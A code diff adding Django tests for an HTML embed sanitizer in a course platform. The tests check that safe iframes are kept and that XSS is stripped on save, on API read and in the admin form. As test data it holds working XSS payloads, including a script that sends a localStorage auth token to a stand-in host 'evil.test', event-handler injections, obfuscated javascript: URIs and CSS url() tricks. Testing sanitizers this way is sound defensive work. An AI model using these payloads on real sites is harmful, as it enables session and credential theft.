@@ -5,6 +5,8 @@ from rest_framework import status
 from rest_framework.test import APITestCase
 
 from cohorts.models import Cohort, PricingPlan
+from curriculum.admin import HTMLEmbedInlineForm
+from curriculum.embed_sanitizer import sanitize_embed_html
 from curriculum.models import (
     HTMLEmbed,
     Lesson,
@@ -320,3 +322,80 @@ class CurriculumModelsAndViewsTests(APITestCase):
         )
         self.assertEqual(upvote_res.status_code, status.HTTP_200_OK)
         self.assertTrue(upvote_res.data["upvoted"])
+
+    def test_html_embed_sanitizes_malicious_payloads_on_save_and_read(self):
+        # Legitimate iframe + static HTML is preserved safely.
+        legit = HTMLEmbed.objects.create(
+            lesson=self.lesson_preview,
+            title="Loom Demo",
+            embed_html=(
+                '<div style="position: relative; padding-bottom: 56.25%; height: 0;">'
+                '<iframe src="https://www.loom.com/embed/abc123" allowfullscreen '
+                'style="position: absolute; top: 0; left: 0; width: 100%; height: 100%;"></iframe>'
+                '</div>'
+            ),
+            order=1,
+        )
+        self.assertIn('src="https://www.loom.com/embed/abc123"', legit.embed_html)
+        self.assertIn("allowfullscreen", legit.embed_html)
+
+        # Malicious payloads are stripped on save.
+        malicious = HTMLEmbed.objects.create(
+            lesson=self.lesson_preview,
+            title="Malicious",
+            embed_html=(
+                '<script>fetch("https://evil.test?t="+localStorage.getItem("auth_token"))</script>'
+                '<svg onload="alert(document.cookie)"><script>alert(1)</script></svg>'
+                '<img src="https://example.com/ok.png" onerror="alert(1)">'
+                '<iframe src="javascript:alert(1)" srcdoc="<script>alert(1)</script>" '
+                'sandbox="allow-same-origin allow-scripts" onload="alert(1)"></iframe>'
+                '<a href="java&#x09;script:alert(1)" target="_blank">click</a>'
+                '<div style="position: fixed; background: url(https://evil.test/bg.png)">hi</div>'
+                '<div style="width: 100%; margin: u\\72l(https://evil.test/bg.png)">ok</div>'
+                '<!-- sneaky comment -->'
+            ),
+            order=2,
+        )
+        self.assertNotIn("<script", malicious.embed_html.lower())
+        self.assertNotIn("<svg", malicious.embed_html.lower())
+        self.assertNotIn("onerror", malicious.embed_html.lower())
+        self.assertNotIn("onload", malicious.embed_html.lower())
+        self.assertNotIn("javascript:", malicious.embed_html.lower())
+        self.assertNotIn("srcdoc", malicious.embed_html.lower())
+        self.assertNotIn("allow-same-origin", malicious.embed_html.lower())
+        self.assertNotIn("position: fixed", malicious.embed_html.lower())
+        self.assertNotIn("url(", malicious.embed_html.lower())
+        self.assertNotIn("\\72", malicious.embed_html.lower())
+        self.assertNotIn("<!--", malicious.embed_html)
+        self.assertIn('<img src="https://example.com/ok.png">', malicious.embed_html)
+
+        # Simulate a legacy/direct-SQL unsanitized row and confirm API serializer sanitizes on read.
+        HTMLEmbed.objects.filter(pk=malicious.pk).update(
+            embed_html='<p>Safe</p><script>alert(document.cookie)</script><img src="https://example.com/a.png" onerror="alert(1)">'
+        )
+        self.client.force_authenticate(user=self.user)
+        res = self.client.get(
+            reverse("lesson-detail", args=[self.cohort.slug, self.lesson_preview.id])
+        )
+        self.assertEqual(res.status_code, status.HTTP_200_OK)
+        embeds = {e["id"]: e["embedHtml"] for e in res.data["lesson"]["embeds"]}
+        served = embeds[malicious.id]
+        self.assertIn("<p>Safe</p>", served)
+        self.assertNotIn("<script", served.lower())
+        self.assertNotIn("onerror", served.lower())
+
+    def test_html_embed_admin_form_rejects_pure_script_payload(self):
+        form = HTMLEmbedInlineForm(
+            data={
+                "lesson": self.lesson_preview.id,
+                "title": "Bad",
+                "embed_html": "<script>alert(document.cookie)</script><style>body{display:none}</style>",
+                "order": 1,
+            }
+        )
+        self.assertFalse(form.is_valid())
+        self.assertIn("embed_html", form.errors)
+
+    def test_sanitize_embed_html_enforces_noopener_on_blank_links(self):
+        out = sanitize_embed_html('<a href="https://example.com" target="_blank">Docs</a>')
+        self.assertIn('rel="noopener noreferrer"', out)
